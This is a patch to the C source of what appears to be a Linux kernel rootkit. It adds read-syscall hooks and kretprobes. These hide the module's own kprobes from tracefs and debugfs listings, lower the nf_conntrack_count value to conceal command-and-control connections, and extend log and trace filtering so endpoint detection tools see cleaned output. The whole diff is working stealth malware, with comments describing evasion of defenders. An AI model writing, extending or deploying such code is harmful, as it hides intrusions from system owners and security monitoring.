@@ -368,6 +368,146 @@ static notrace ssize_t filter_cgroup_pids(char __user *user_buf, ssize_t bytes_r
     return filtered_len;
 }
 
+#if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
+/* v8.12 (KP-L1): the kprobe backend's own footprint. On <4.17 every
+ * hook is a live kprobe, and debugfs/tracefs exposes the full list:
+ * /sys/kernel/{debug,tracing}/kprobes/list prints "addr k sym+off" for
+ * each probe (vfs_readlink, ctnetlink_dump_table, sys_read, ...) and
+ * kprobes/events lists the registered events. Filter those reads
+ * line-wise: drop any line whose symbol token is one we hook. Same
+ * observable as the >=4.17 kprobes/list token filter, which runs in
+ * the ftrace vfs_read path. GFP_ATOMIC + non-sleeping checks only —
+ * this runs in the sys_read kretprobe trampoline. */
+static notrace bool is_kprobes_node_file(struct file *file)
+{
+    const char *name, *parent;
+    struct super_block *sb;
+
+    if (!file || !file->f_path.dentry)
+        return false;
+    name = file->f_path.dentry->d_name.name;
+    if (!name)
+        return false;
+    if (strcmp(name, "list") != 0 && strcmp(name, "events") != 0 &&
+        strcmp(name, "blacklist") != 0 && strcmp(name, "touched") != 0)
+        return false;
+    {
+        struct dentry *p = file->f_path.dentry->d_parent;
+
+        parent = p ? p->d_name.name : NULL;
+        if (!parent || strcmp(parent, "kprobes") != 0)
+            return false;
+    }
+    sb = file->f_path.mnt ? file->f_path.mnt->mnt_sb : NULL;
+    if (!sb || !sb->s_type || !sb->s_type->name)
+        return false;
+    return strcmp(sb->s_type->name, "debugfs") == 0 ||
+           strcmp(sb->s_type->name, "tracefs") == 0;
+}
+
+static notrace bool kprobes_line_has_hook(const char *line)
+{
+    const char *tok;
+    char tmp[KSYM_NAME_LEN];
+    size_t tl;
+
+    tok = line;
+    while (*tok) {
+        while (*tok == ' ' || *tok == '\t')
+            tok++;
+        if (!*tok)
+            break;
+        tl = 0;
+        while (tok[tl] && tok[tl] != ' ' && tok[tl] != '\t' &&
+               tok[tl] != '\n' && tl + 1 < sizeof(tmp))
+            tl++;
+        if (tl > 0 && tl < sizeof(tmp)) {
+            memcpy(tmp, tok, tl);
+            tmp[tl] = '\0';
+            /* "sym+off/size [mod]" — strip the kallsyms decorations. */
+            if (sd_is_hooked_symbol(tmp))
+                return true;
+            {
+                char *plus = strchr(tmp, '+');
+
+                if (plus) {
+                    *plus = '\0';
+                    if (sd_is_hooked_symbol(tmp))
+                        return true;
+                }
+            }
+        }
+        tok += tl;
+        while (*tok && *tok != ' ' && *tok != '\t')
+            tok++;
+    }
+    return false;
+}
+
+static notrace ssize_t filter_kprobes_list_output(char __user *user_buf,
+                                                  ssize_t bytes_read)
+{
+    char *kernel_buf, *filtered_buf, *line_start, *line_end;
+    ssize_t filtered_len = 0;
+
+    if (bytes_read <= 0 || !user_buf)
+        return bytes_read;
+    if (bytes_read > MAX_CAP)
+        bytes_read = MAX_CAP;
+
+    kernel_buf = kmalloc(bytes_read + 1, GFP_ATOMIC);
+    if (!kernel_buf)
+        return bytes_read;
+    if (copy_from_user(kernel_buf, user_buf, bytes_read)) {
+        kfree(kernel_buf);
+        return bytes_read;
+    }
+    kernel_buf[bytes_read] = '\0';
+
+    filtered_buf = kmalloc(bytes_read + 1, GFP_ATOMIC);
+    if (!filtered_buf) {
+        kfree(kernel_buf);
+        return bytes_read;
+    }
+
+    line_start = kernel_buf;
+    while ((line_end = strchr(line_start, '\n'))) {
+        size_t line_len = line_end - line_start;
+        char saved = *line_end;
+
+        *line_end = '\0';
+        if (!kprobes_line_has_hook(line_start)) {
+            if (filtered_len + (ssize_t)line_len + 1 <= bytes_read) {
+                memcpy(filtered_buf + filtered_len, line_start, line_len);
+                filtered_len += line_len;
+                filtered_buf[filtered_len++] = '\n';
+            }
+        }
+        *line_end = saved;
+        line_start = line_end + 1;
+    }
+    if (*line_start && !kprobes_line_has_hook(line_start)) {
+        size_t line_len = strlen(line_start);
+
+        if (filtered_len + (ssize_t)line_len <= bytes_read) {
+            memcpy(filtered_buf + filtered_len, line_start, line_len);
+            filtered_len += line_len;
+        }
+    }
+
+    if (filtered_len != bytes_read &&
+        copy_to_user(user_buf, filtered_buf, filtered_len)) {
+        kfree(kernel_buf);
+        kfree(filtered_buf);
+        return bytes_read;
+    }
+    kfree(kernel_buf);
+    kfree(filtered_buf);
+    return filtered_len;
+}
+
+#endif /* <4.17: kprobes-list filter helpers */
+
 static notrace bool is_real_ftrace_enabled(struct file *file)
 {
     const char *name = NULL;
@@ -779,6 +919,65 @@ static notrace bool is_nf_conntrack_file(struct file *file)
     return true;
 }
 
+/* /proc/sys/net/netfilter/nf_conntrack_count: sysctl read. */
+extern int nch_conntrack_hidden_delta(void);
+
+static notrace bool is_nf_conntrack_count_file(struct file *file)
+{
+    const char *name;
+    struct dentry *dentry, *parent;
+
+    if (!file || !file->f_path.dentry)
+        return false;
+
+    dentry = file->f_path.dentry;
+    name = dentry->d_name.name;
+
+    if (!name || strcmp(name, "nf_conntrack_count") != 0)
+        return false;
+
+    parent = dentry->d_parent;
+    if (!parent || !parent->d_name.name || strcmp(parent->d_name.name, "netfilter") != 0)
+        return false;
+
+    return true;
+}
+
+static notrace ssize_t rewrite_conntrack_count(char __user *user_buf,
+                                                ssize_t bytes_read)
+{
+    int delta = nch_conntrack_hidden_delta();
+    char kbuf[24];
+    long val;
+    char *end;
+    long new_val;
+    int len;
+
+    if (delta <= 0 || bytes_read <= 0 || bytes_read >= (ssize_t)sizeof(kbuf))
+        return bytes_read;
+
+    if (copy_from_user(kbuf, user_buf, bytes_read) != 0)
+        return bytes_read;
+    kbuf[bytes_read] = '\0';
+
+    val = simple_strtol(kbuf, &end, 10);
+    if (end == kbuf)
+        return bytes_read;
+
+    new_val = val - delta;
+    if (new_val < 0)
+        new_val = 0;
+
+    len = snprintf(kbuf, sizeof(kbuf), "%ld\n", new_val);
+    if (len <= 0 || (size_t)len >= sizeof(kbuf))
+        return bytes_read;
+
+    if (copy_to_user(user_buf, kbuf, len) != 0)
+        return bytes_read;
+
+    return (ssize_t)len;
+}
+
 static notrace bool line_contains_hidden_ip(const char *line)
 {
     char ip_str[20];
@@ -1083,6 +1282,15 @@ notrace static bool should_filter_file(const char *filename) {
         strcmp(filename, "enabled_functions") == 0 ||
         strcmp(filename, "available_filter_functions") == 0 ||
         strcmp(filename, "available_filter_functions_addrs") == 0 ||
+        /* loop20 F-2/F-5 (research_tracing_kprobe_events_footprint):
+         * kprobe_events / dynamic_events (6.x merged file) / kprobe_
+         * profile name the probe sites the kprobe backend registers —
+         * line-filter them like the rest of tracefs, dropping only the
+         * lines that carry a hooked symbol so the file keeps its
+         * natural shape. */
+        strcmp(filename, "kprobe_events") == 0 ||
+        strcmp(filename, "dynamic_events") == 0 ||
+        strcmp(filename, "kprobe_profile") == 0 ||
         strcmp(filename, "debug") == 0 || strcmp(filename, "trace") == 0 ||
         strcmp(filename, "vmallocinfo") == 0 ||
         strcmp(filename, "trace_pipe") == 0 ||
@@ -1095,6 +1303,7 @@ notrace static bool should_filter_file(const char *filename) {
         strcmp(filename, "syslog") == 0 ||
         strcmp(filename, "auth.log") == 0 ||
         strcmp(filename, "kcore") == 0 ||
+        strcmp(filename, "vmcore") == 0 ||
         strcmp(filename, "list") == 0 ||
         /* v8.5 (critic L1/L7/P1): auditd trail, RHEL-family log names,
          * rotated copies, and root's crontab spool. */
@@ -1150,11 +1359,10 @@ notrace bool is_blocked_proc_file(struct file *file) {
     if (!file || !file->f_path.dentry)
         return false;
     name = file->f_path.dentry->d_name.name;
-    if (!name || (strcmp(name, "kcore") != 0 &&
-                  strcmp(name, "vmallocinfo") != 0))
+    if (!nch_proc_secret_name(name))
         return false;
     /* Basename alone would deny an innocent file that merely shares the name
-     * (measured: /tmp/kcntl/kcore was blocked). These two secrets exist only
+     * (measured: /tmp/kcntl/kcore was blocked). These secrets exist only
      * on procfs, so require the mount to actually be proc. */
     {
         struct super_block *sb = file->f_path.mnt ?
@@ -1290,16 +1498,22 @@ notrace static bool line_contains_sensitive_info(const char *line)
                     tmp[tl] = '\0';
                     if (sd_is_hooked_symbol(tmp))
                         return true;
-                    /* kprobes/list resolves addr-only probes with %pS:
-                     * our ICMP hook and the two netlink filters would
-                     * otherwise print icmp_rcv+/netlink_dump+/netlink_unicast+. */
-                    if ((strncmp(tmp, "icmp_rcv", 8) == 0 &&
-                         (tmp[8] == '\0' || tmp[8] == '+')) ||
-                        (strncmp(tmp, "netlink_dump", 12) == 0 &&
-                         (tmp[12] == '\0' || tmp[12] == '+')) ||
-                        (strncmp(tmp, "netlink_unicast", 15) == 0 &&
-                         (tmp[15] == '\0' || tmp[15] == '+')))
-                        return true;
+                    /* kprobe_profile prints 'sym+off count errors' and
+                     * kallsyms resolves addr-only probes as 'sym+0x...':
+                     * also match the symbol part before a '+offset'
+                     * suffix (replaces the old icmp_rcv/netlink_*
+                     * special-cases, which only covered three names). */
+                    {
+                        const char *plus = strchr(tmp, '+');
+                        if (plus && plus != tmp) {
+                            /* sd_is_hooked_symbol needs a NUL-terminated
+                             * name; truncate in place, the token copy
+                             * tmp[] is scratch. */
+                            *(char *)plus = '\0';
+                            if (sd_is_hooked_symbol(tmp))
+                                return true;
+                        }
+                    }
                 }
                 tok = st + tl;
                 tokens++;
@@ -1558,6 +1772,184 @@ notrace static ssize_t filter_kmsg_line(char __user *user_buf, ssize_t bytes_rea
     return ret;
 }
 
+/* Filter a kernel buffer in place, keeping only complete non-sensitive
+ * lines (same semantics as filter_buffer_content). */
+static notrace size_t filter_kernel_lines(char *buf, size_t len)
+{
+    char *line_start = buf, *line_end;
+    size_t out = 0;
+
+    while ((line_end = strchr(line_start, '\n'))) {
+        size_t line_len = (size_t)(line_end - line_start);
+        char saved = *line_end;
+
+        *line_end = '\0';
+        if (!line_contains_sensitive_info(line_start)) {
+            if (out != (size_t)(line_start - buf))
+                memmove(buf + out, line_start, line_len);
+            out += line_len;
+            buf[out++] = '\n';
+        }
+        *line_end = saved;
+        line_start = line_end + 1;
+    }
+    return out;
+}
+
+/* Gather readv/preadv iovecs, filter the whole logical buffer, then scatter
+ * the filtered bytes back. The old code only copied the first iovec and
+ * ignored the rest, so multi-iovec reads leaked sensitive lines or wrote
+ * orig_res bytes into a shorter first iovec. compat=true is the 8-byte
+ * ia32 iovec layout (u32 base, u32 len). */
+static notrace ssize_t filter_iov_content(void __user *uiov, unsigned long iovcnt,
+                                          ssize_t orig_res, bool is_kmsg,
+                                          bool compat)
+{
+    void *iovbuf = NULL, *kbuf = NULL;
+    size_t total, esz, off = 0;
+    unsigned long i;
+    ssize_t ret = orig_res;
+
+    if (!uiov || orig_res <= 0 || iovcnt == 0 || iovcnt > 1024)
+        return orig_res;
+
+    total = (size_t)orig_res;
+    if (total > MAX_CAP)
+        total = MAX_CAP;
+    esz = compat ? 8 : sizeof(struct iovec);
+
+    iovbuf = kvmalloc(iovcnt * esz, GFP_KERNEL);
+    if (!iovbuf)
+        return orig_res;
+    if (copy_from_user(iovbuf, uiov, iovcnt * esz)) {
+        kvfree(iovbuf);
+        return orig_res;
+    }
+    kbuf = kvmalloc(total + 1, GFP_KERNEL);
+    if (!kbuf) {
+        kvfree(iovbuf);
+        return orig_res;
+    }
+
+    for (i = 0; i < iovcnt && off < total; i++) {
+        u64 base = 0, len = 0;
+        size_t n;
+        char *slot = (char *)iovbuf + i * esz;
+
+        if (compat) {
+            u32 cbase, clen;
+            memcpy(&cbase, slot, 4);
+            memcpy(&clen, slot + 4, 4);
+            base = cbase;
+            len = clen;
+        } else {
+            struct iovec kv;
+            memcpy(&kv, slot, sizeof(kv));
+            base = (u64)(unsigned long)kv.iov_base;
+            len = kv.iov_len;
+        }
+        if (!base || !len)
+            continue;
+        n = (size_t)len;
+        if (n > total - off)
+            n = total - off;
+        if (copy_from_user((char *)kbuf + off,
+                           (void __user *)(unsigned long)base, n)) {
+            kvfree(kbuf);
+            kvfree(iovbuf);
+            return orig_res;
+        }
+        off += n;
+    }
+    if (off < total) {
+        kvfree(kbuf);
+        kvfree(iovbuf);
+        return orig_res;
+    }
+    ((char *)kbuf)[total] = '\0';
+
+    if (is_kmsg) {
+        ret = line_contains_sensitive_info((char *)kbuf) ? 0 : (ssize_t)total;
+    } else {
+        ret = (ssize_t)filter_kernel_lines((char *)kbuf, total);
+    }
+    if (ret > 0) {
+        size_t out_off = 0, remain = (size_t)ret;
+        for (i = 0; i < iovcnt && remain; i++) {
+            u64 base = 0, len = 0;
+            size_t n;
+            char *slot = (char *)iovbuf + i * esz;
+
+            if (compat) {
+                u32 cbase, clen;
+                memcpy(&cbase, slot, 4);
+                memcpy(&clen, slot + 4, 4);
+                base = cbase;
+                len = clen;
+            } else {
+                struct iovec kv;
+                memcpy(&kv, slot, sizeof(kv));
+                base = (u64)(unsigned long)kv.iov_base;
+                len = kv.iov_len;
+            }
+            if (!base || !len)
+                continue;
+            n = (size_t)len;
+            if (n > remain)
+                n = remain;
+            if (copy_to_user((void __user *)(unsigned long)base,
+                             (char *)kbuf + out_off, n)) {
+                ret = -EFAULT;
+                break;
+            }
+            out_off += n;
+            remain -= n;
+        }
+        if (ret > 0 && remain)
+            ret = -EFAULT;
+    }
+    kvfree(kbuf);
+    kvfree(iovbuf);
+    return ret;
+}
+
+/* Serve the available_filter_functions cache from the first iovec using the
+ * correct 8-byte ia32 compat layout (or the native struct iovec). */
+static notrace ssize_t aff_cache_serve_first_iov(struct file *file,
+                                                 void __user *uiov,
+                                                 bool compat)
+{
+    void *tmp;
+    void __user *base = NULL;
+    size_t len = 0, esz = compat ? 8 : sizeof(struct iovec);
+
+    if (!uiov)
+        return -1;
+    tmp = kmalloc(esz, GFP_KERNEL);
+    if (!tmp)
+        return -1;
+    if (copy_from_user(tmp, uiov, esz)) {
+        kfree(tmp);
+        return -1;
+    }
+    if (compat) {
+        u32 cbase, clen;
+        memcpy(&cbase, tmp, 4);
+        memcpy(&clen, (char *)tmp + 4, 4);
+        base = (void __user *)(unsigned long)cbase;
+        len = clen;
+    } else {
+        struct iovec kv;
+        memcpy(&kv, tmp, sizeof(kv));
+        base = kv.iov_base;
+        len = kv.iov_len;
+    }
+    kfree(tmp);
+    if (!base || !len)
+        return -1;
+    return aff_cache_serve(file, base, len);
+}
+
 static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
     struct file *file;
     const char *filename;
@@ -1739,6 +2131,23 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
         if (orig_res <= 0)
             return orig_res;
         return filter_conntrack_output(user_buf, orig_res);
+    }
+
+    /* nf_conntrack_count reconciliation (critic finding): the conntrack
+     * filters drop the C2 flows but the global counter keeps counting
+     * them — `count` exceeding the visible table is a tamper oracle.
+     * Rewrite the ASCII value down by the number of entries the last
+     * filtered dump removed (nch_conntrack_hidden_delta, hiding_tcp.c).
+     * f_pos guard mirrors the tainted handler: EOF after first read. */
+    if (is_nf_conntrack_count_file(file)) {
+        const char *cnt_name = file->f_path.dentry ?
+                               file->f_path.dentry->d_name.name : NULL;
+        (void)cnt_name;
+        orig_res = orig_read(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return rewrite_conntrack_count(user_buf, orig_res);
     }
 
     if (is_trace_pipe_file(file)) {
@@ -2282,42 +2691,9 @@ static notrace noinline asmlinkage ssize_t hook_preadv(const struct pt_regs *reg
     }
 
     is_kmsg = is_kmsg_device(filename);
-    if (is_kmsg) {
-        /* HARDENED_USERCOPY (Ubuntu 5.4/5.15): stack buffers passed to
-         * copy_from_user in ftrace-hooked functions fail the frame-based
-         * object-size check. Use kmalloc'd memory. */
-        struct iovec *iov_copy = kmalloc(sizeof(*iov_copy), GFP_KERNEL);
-        if (!iov_copy) {
-            fput(file);
-            return orig_res;
-        }
-        if (copy_from_user(iov_copy, iov, sizeof(*iov_copy))) {
-            kfree(iov_copy);
-            fput(file);
-            return orig_res;
-        }
-        filtered = filter_kmsg_line(iov_copy->iov_base, orig_res);
-        kfree(iov_copy);
-        fput(file);
-        return filtered;
-    }
-
-    {
-        struct iovec *iov_copy = kmalloc(sizeof(*iov_copy), GFP_KERNEL);
-        if (!iov_copy) {
-            fput(file);
-            return orig_res;
-        }
-        if (copy_from_user(iov_copy, iov, sizeof(*iov_copy))) {
-            kfree(iov_copy);
-            fput(file);
-            return orig_res;
-        }
-        filtered = filter_buffer_content(iov_copy->iov_base, orig_res);
-        kfree(iov_copy);
-        fput(file);
-        return filtered;
-    }
+    filtered = filter_iov_content(iov, regs->dx, orig_res, is_kmsg, false);
+    fput(file);
+    return filtered;
 }
 
 /* v8.6 (L4): preadv2 (syscall 327) was in no hook table — an EDR reading
@@ -2348,10 +2724,7 @@ static notrace noinline asmlinkage ssize_t hook_preadv2(const struct pt_regs *re
     if (should_blank_tracefs()) {
         if (is_tracefs_list_file(file, "available_filter_functions") ||
             is_tracefs_list_file(file, "available_filter_functions_addrs")) {
-            struct iovec iov0;
-            ssize_t got = -1;
-            if (copy_from_user(&iov0, iov, sizeof(iov0)) == 0)
-                got = aff_cache_serve(file, iov0.iov_base, iov0.iov_len);
+            ssize_t got = aff_cache_serve_first_iov(file, iov, false);
             if (got >= 0) { fput(file); return got; }
             fput(file);
             return 0;
@@ -2375,23 +2748,9 @@ static notrace noinline asmlinkage ssize_t hook_preadv2(const struct pt_regs *re
     }
 
     is_kmsg = is_kmsg_device(filename);
-    {
-        struct iovec *iov_copy = kmalloc(sizeof(*iov_copy), GFP_KERNEL);
-        if (!iov_copy) {
-            fput(file);
-            return orig_res;
-        }
-        if (copy_from_user(iov_copy, iov, sizeof(*iov_copy))) {
-            kfree(iov_copy);
-            fput(file);
-            return orig_res;
-        }
-        filtered = is_kmsg ? filter_kmsg_line(iov_copy->iov_base, orig_res)
-                           : filter_buffer_content(iov_copy->iov_base, orig_res);
-        kfree(iov_copy);
-        fput(file);
-        return filtered;
-    }
+    filtered = filter_iov_content(iov, regs->dx, orig_res, is_kmsg, false);
+    fput(file);
+    return filtered;
 }
 
 static notrace noinline asmlinkage ssize_t hook_preadv_ia32(const struct pt_regs *regs) {
@@ -2419,10 +2778,7 @@ static notrace noinline asmlinkage ssize_t hook_preadv_ia32(const struct pt_regs
     if (should_blank_tracefs()) {
         if (is_tracefs_list_file(file, "available_filter_functions") ||
             is_tracefs_list_file(file, "available_filter_functions_addrs")) {
-            struct iovec iov0;
-            ssize_t got = -1;
-            if (copy_from_user(&iov0, iov, sizeof(iov0)) == 0)
-                got = aff_cache_serve(file, iov0.iov_base, iov0.iov_len);
+            ssize_t got = aff_cache_serve_first_iov(file, iov, true);
             if (got >= 0) { fput(file); return got; }
             fput(file);
             return 0;
@@ -2446,42 +2802,9 @@ static notrace noinline asmlinkage ssize_t hook_preadv_ia32(const struct pt_regs
     }
 
     is_kmsg = is_kmsg_device(filename);
-    if (is_kmsg) {
-        /* HARDENED_USERCOPY (Ubuntu 5.4/5.15): stack buffers passed to
-         * copy_from_user in ftrace-hooked functions fail the frame-based
-         * object-size check. Use kmalloc'd memory. */
-        struct iovec *iov_copy = kmalloc(sizeof(*iov_copy), GFP_KERNEL);
-        if (!iov_copy) {
-            fput(file);
-            return orig_res;
-        }
-        if (copy_from_user(iov_copy, iov, sizeof(*iov_copy))) {
-            kfree(iov_copy);
-            fput(file);
-            return orig_res;
-        }
-        filtered = filter_kmsg_line(iov_copy->iov_base, orig_res);
-        kfree(iov_copy);
-        fput(file);
-        return filtered;
-    }
-
-    {
-        struct iovec *iov_copy = kmalloc(sizeof(*iov_copy), GFP_KERNEL);
-        if (!iov_copy) {
-            fput(file);
-            return orig_res;
-        }
-        if (copy_from_user(iov_copy, iov, sizeof(*iov_copy))) {
-            kfree(iov_copy);
-            fput(file);
-            return orig_res;
-        }
-        filtered = filter_buffer_content(iov_copy->iov_base, orig_res);
-        kfree(iov_copy);
-        fput(file);
-        return filtered;
-    }
+    filtered = filter_iov_content(iov, regs->dx, orig_res, is_kmsg, true);
+    fput(file);
+    return filtered;
 }
 static notrace noinline asmlinkage ssize_t hook_preadv2_ia32(const struct pt_regs *regs) {
     struct file *file;
@@ -2508,10 +2831,7 @@ static notrace noinline asmlinkage ssize_t hook_preadv2_ia32(const struct pt_reg
     if (should_blank_tracefs()) {
         if (is_tracefs_list_file(file, "available_filter_functions") ||
             is_tracefs_list_file(file, "available_filter_functions_addrs")) {
-            struct iovec iov0;
-            ssize_t got = -1;
-            if (copy_from_user(&iov0, iov, sizeof(iov0)) == 0)
-                got = aff_cache_serve(file, iov0.iov_base, iov0.iov_len);
+            ssize_t got = aff_cache_serve_first_iov(file, iov, true);
             if (got >= 0) { fput(file); return got; }
             fput(file);
             return 0;
@@ -2535,42 +2855,9 @@ static notrace noinline asmlinkage ssize_t hook_preadv2_ia32(const struct pt_reg
     }
 
     is_kmsg = is_kmsg_device(filename);
-    if (is_kmsg) {
-        /* HARDENED_USERCOPY (Ubuntu 5.4/5.15): stack buffers passed to
-         * copy_from_user in ftrace-hooked functions fail the frame-based
-         * object-size check. Use kmalloc'd memory. */
-        struct iovec *iov_copy = kmalloc(sizeof(*iov_copy), GFP_KERNEL);
-        if (!iov_copy) {
-            fput(file);
-            return orig_res;
-        }
-        if (copy_from_user(iov_copy, iov, sizeof(*iov_copy))) {
-            kfree(iov_copy);
-            fput(file);
-            return orig_res;
-        }
-        filtered = filter_kmsg_line(iov_copy->iov_base, orig_res);
-        kfree(iov_copy);
-        fput(file);
-        return filtered;
-    }
-
-    {
-        struct iovec *iov_copy = kmalloc(sizeof(*iov_copy), GFP_KERNEL);
-        if (!iov_copy) {
-            fput(file);
-            return orig_res;
-        }
-        if (copy_from_user(iov_copy, iov, sizeof(*iov_copy))) {
-            kfree(iov_copy);
-            fput(file);
-            return orig_res;
-        }
-        filtered = filter_buffer_content(iov_copy->iov_base, orig_res);
-        kfree(iov_copy);
-        fput(file);
-        return filtered;
-    }
+    filtered = filter_iov_content(iov, regs->dx, orig_res, is_kmsg, true);
+    fput(file);
+    return filtered;
 }
 
 static notrace noinline asmlinkage ssize_t hook_readv(const struct pt_regs *regs) {
@@ -2598,10 +2885,7 @@ static notrace noinline asmlinkage ssize_t hook_readv(const struct pt_regs *regs
     if (should_blank_tracefs()) {
         if (is_tracefs_list_file(file, "available_filter_functions") ||
             is_tracefs_list_file(file, "available_filter_functions_addrs")) {
-            struct iovec iov0;
-            ssize_t got = -1;
-            if (copy_from_user(&iov0, iov, sizeof(iov0)) == 0)
-                got = aff_cache_serve(file, iov0.iov_base, iov0.iov_len);
+            ssize_t got = aff_cache_serve_first_iov(file, iov, false);
             if (got >= 0) { fput(file); return got; }
             fput(file);
             return 0;
@@ -2625,42 +2909,9 @@ static notrace noinline asmlinkage ssize_t hook_readv(const struct pt_regs *regs
     }
 
     is_kmsg = is_kmsg_device(filename);
-    if (is_kmsg) {
-        /* HARDENED_USERCOPY (Ubuntu 5.4/5.15): stack buffers passed to
-         * copy_from_user in ftrace-hooked functions fail the frame-based
-         * object-size check. Use kmalloc'd memory. */
-        struct iovec *iov_copy = kmalloc(sizeof(*iov_copy), GFP_KERNEL);
-        if (!iov_copy) {
-            fput(file);
-            return orig_res;
-        }
-        if (copy_from_user(iov_copy, iov, sizeof(*iov_copy))) {
-            kfree(iov_copy);
-            fput(file);
-            return orig_res;
-        }
-        filtered = filter_kmsg_line(iov_copy->iov_base, orig_res);
-        kfree(iov_copy);
-        fput(file);
-        return filtered;
-    }
-
-    {
-        struct iovec *iov_copy = kmalloc(sizeof(*iov_copy), GFP_KERNEL);
-        if (!iov_copy) {
-            fput(file);
-            return orig_res;
-        }
-        if (copy_from_user(iov_copy, iov, sizeof(*iov_copy))) {
-            kfree(iov_copy);
-            fput(file);
-            return orig_res;
-        }
-        filtered = filter_buffer_content(iov_copy->iov_base, orig_res);
-        kfree(iov_copy);
-        fput(file);
-        return filtered;
-    }
+    filtered = filter_iov_content(iov, regs->dx, orig_res, is_kmsg, false);
+    fput(file);
+    return filtered;
 }
 
 static notrace noinline asmlinkage ssize_t hook_readv_ia32(const struct pt_regs *regs) {
@@ -2688,10 +2939,7 @@ static notrace noinline asmlinkage ssize_t hook_readv_ia32(const struct pt_regs 
     if (should_blank_tracefs()) {
         if (is_tracefs_list_file(file, "available_filter_functions") ||
             is_tracefs_list_file(file, "available_filter_functions_addrs")) {
-            struct iovec iov0;
-            ssize_t got = -1;
-            if (copy_from_user(&iov0, iov, sizeof(iov0)) == 0)
-                got = aff_cache_serve(file, iov0.iov_base, iov0.iov_len);
+            ssize_t got = aff_cache_serve_first_iov(file, iov, true);
             if (got >= 0) { fput(file); return got; }
             fput(file);
             return 0;
@@ -2715,42 +2963,9 @@ static notrace noinline asmlinkage ssize_t hook_readv_ia32(const struct pt_regs 
     }
 
     is_kmsg = is_kmsg_device(filename);
-    if (is_kmsg) {
-        /* HARDENED_USERCOPY (Ubuntu 5.4/5.15): stack buffers passed to
-         * copy_from_user in ftrace-hooked functions fail the frame-based
-         * object-size check. Use kmalloc'd memory. */
-        struct iovec *iov_copy = kmalloc(sizeof(*iov_copy), GFP_KERNEL);
-        if (!iov_copy) {
-            fput(file);
-            return orig_res;
-        }
-        if (copy_from_user(iov_copy, iov, sizeof(*iov_copy))) {
-            kfree(iov_copy);
-            fput(file);
-            return orig_res;
-        }
-        filtered = filter_kmsg_line(iov_copy->iov_base, orig_res);
-        kfree(iov_copy);
-        fput(file);
-        return filtered;
-    }
-
-    {
-        struct iovec *iov_copy = kmalloc(sizeof(*iov_copy), GFP_KERNEL);
-        if (!iov_copy) {
-            fput(file);
-            return orig_res;
-        }
-        if (copy_from_user(iov_copy, iov, sizeof(*iov_copy))) {
-            kfree(iov_copy);
-            fput(file);
-            return orig_res;
-        }
-        filtered = filter_buffer_content(iov_copy->iov_base, orig_res);
-        kfree(iov_copy);
-        fput(file);
-        return filtered;
-    }
+    filtered = filter_iov_content(iov, regs->dx, orig_res, is_kmsg, true);
+    fput(file);
+    return filtered;
 }
 
 static notrace int hook_sched_debug_show(struct seq_file *m, void *v) {
@@ -2922,9 +3137,124 @@ static struct ftrace_hook hooks[] = {
 static notrace int hook_tracing_set_tracer_kp(struct pt_regs *regs) {
     return NCH_HIDE_ZERO;
 }
+
+/* P6 phase 10: /proc read filtering on the kprobe backend. The ftrace
+ * tier filters sys_read/pread64 output through the dispatcher above;
+ * on <4.17 nothing filtered /proc/net/nf_conntrack, cgroup.procs,
+ * /proc/<pid>/children, the tasks json view, or nf_conntrack_count.
+ * A kretprobe pair on sys_read post-filters the buffer the real read
+ * already filled: the entry handler saves fd/buf/count, the ret handler
+ * resolves the file via fget and rewrites the user buffer + return.
+ * Single-pass only — the ftrace tier's bounded retry loops (kmsg,
+ * empty-chunk carry-forward) cannot re-issue the read from a kretprobe,
+ * so a chunk that filters to nothing surfaces as a short read instead.
+ * copy_from_user/copy_to_user are safe here: no sleeping, extable
+ * handles faults; fget/fput only touch refcounts. */
+struct kret_read_data {
+    int fd;
+    char __user *buf;
+    size_t count;
+};
+
+static int kret_read_entry(struct kretprobe_instance *ri,
+                            struct pt_regs *regs)
+{
+    struct kret_read_data *d = (struct kret_read_data *)ri->data;
+
+    d->fd    = (int)regs->di;
+    d->buf   = (char __user *)regs->si;
+    d->count = (size_t)regs->dx;
+    return 0;
+}
+
+static int kret_read_ret(struct kretprobe_instance *ri,
+                          struct pt_regs *regs)
+{
+    struct kret_read_data *d = (struct kret_read_data *)ri->data;
+    long ret = (long)regs->ax;
+    struct file *file;
+    int err = 0;
+    long new_len;
+
+    if (ret <= 0 || !d->buf || d->count < (size_t)ret)
+        return 0;
+
+    file = fget(d->fd);
+    if (!file)
+        return 0;
+
+    if (is_nf_conntrack_file(file)) {
+        new_len = filter_conntrack_output(d->buf, ret);
+        fput(file);
+        if (new_len >= 0 && new_len != ret)
+            regs->ax = new_len;
+        return 0;
+    }
+    if (is_nf_conntrack_count_file(file)) {
+        new_len = rewrite_conntrack_count(d->buf, ret);
+        fput(file);
+        if (new_len >= 0 && new_len != ret)
+            regs->ax = new_len;
+        return 0;
+    }
+    if (is_cgroup_pid_file(file)) {
+        new_len = filter_cgroup_pids(d->buf, ret);
+        fput(file);
+        if (new_len >= 0 && new_len != ret)
+            regs->ax = new_len;
+        return 0;
+    }
+    if (is_proc_children_file(file)) {
+        new_len = filter_proc_children_pids(d->buf, ret);
+        fput(file);
+        if (new_len >= 0 && new_len != ret)
+            regs->ax = new_len;
+        return 0;
+    }
+    if (hidden_count > 0 && is_procfs_file(file)) {
+        new_len = filter_proc_json_tasks(d->buf, ret);
+        fput(file);
+        if (new_len >= 0 && new_len != ret)
+            regs->ax = new_len;
+        return 0;
+    }
+    if (is_kprobes_node_file(file)) {
+        new_len = filter_kprobes_list_output(d->buf, ret);
+        fput(file);
+        if (new_len >= 0 && new_len != ret)
+            regs->ax = new_len;
+        return 0;
+    }
+    if (is_trace_pipe_file(file)) {
+        if (is_ftrace_fake_disabled()) {
+            fput(file);
+            new_len = filter_trace_pipe_output(d->buf, ret);
+            if (new_len >= 0 && new_len != ret)
+                regs->ax = new_len;
+            return 0;
+        }
+        fput(file);
+        return 0;
+    }
+    if (is_trace_file(file)) {
+        bool fake_disabled = is_ftrace_fake_disabled();
+        fput(file);
+        if (fake_disabled) {
+            /* ftrace fake-disabled: the read already served real data
+             * on this boot path; blank it the way the ftrace tier does. */
+            regs->ax = 0;
+        }
+        return 0;
+    }
+    fput(file);
+    return 0;
+}
+
 static struct ftrace_hook hooks[] = {
     { .name = "tracing_set_tracer", .function = hook_tracing_set_tracer_kp,
       .original = NULL },
+    KHOOK_KRET("__x64_sys_read", kret_read_entry, kret_read_ret,
+               sizeof(struct kret_read_data)),
 };
 #endif
 
